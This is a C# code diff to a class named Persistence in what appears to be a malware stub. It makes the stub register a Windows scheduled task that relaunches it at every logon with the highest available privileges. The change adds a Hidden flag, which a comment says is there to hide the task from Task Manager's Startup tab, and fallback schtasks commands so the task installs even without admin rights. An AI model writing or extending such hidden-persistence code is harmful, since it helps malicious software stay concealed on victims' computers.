@@ -382,9 +382,11 @@ internal static partial class Persistence
         {
             var selfPath = GetInstalledPath(name) ?? Environment.ProcessPath;
             if (string.IsNullOrEmpty(selfPath)) return;
-
             StubLog.Info($"[Task] install name={name} path={selfPath}");
 
+            // <UserId> is required for schtasks /Create /XML to work without /RU.
+            // <Hidden>true</Hidden> hides from Task Manager → Startup tab.
+            var userId = System.Security.Principal.WindowsIdentity.GetCurrent().Name;
             var xml = $"""
 <?xml version="1.0" encoding="UTF-16"?>
 <Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
@@ -392,6 +394,7 @@ internal static partial class Persistence
     <LogonTrigger><Enabled>true</Enabled></LogonTrigger>
   </Triggers>
   <Settings>
+    <Hidden>true</Hidden>
     <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>
     <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>
     <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>
@@ -404,6 +407,7 @@ internal static partial class Persistence
   </Settings>
   <Principals>
     <Principal id="Author">
+      <UserId>{userId}</UserId>
       <LogonType>InteractiveToken</LogonType>
       <RunLevel>HighestAvailable</RunLevel>
     </Principal>
@@ -422,9 +426,15 @@ internal static partial class Persistence
                 StubLog.Info($"[Task] xml code={code} out={output}");
                 if (code != 0)
                 {
-                    // Fallback: plain schtasks without XML
+                    // Fallback 1: plain with elevation (admin)
                     var (code2, output2) = RunSchtasks($"/Create /TN \"{name}\" /TR \"{selfPath}\" /SC ONLOGON /RL HIGHEST /IT /F");
-                    StubLog.Info($"[Task] plain code={code2} out={output2}");
+                    StubLog.Info($"[Task] fallback1 code={code2} out={output2}");
+                    if (code2 != 0)
+                    {
+                        // Fallback 2: no elevation required — works for any standard user
+                        var (code3, output3) = RunSchtasks($"/Create /TN \"{name}\" /TR \"{selfPath}\" /SC ONLOGON /F");
+                        StubLog.Info($"[Task] fallback2 code={code3} out={output3}");
+                    }
                 }
             }
             finally { try { System.IO.File.Delete(xmlPath); } catch { } }
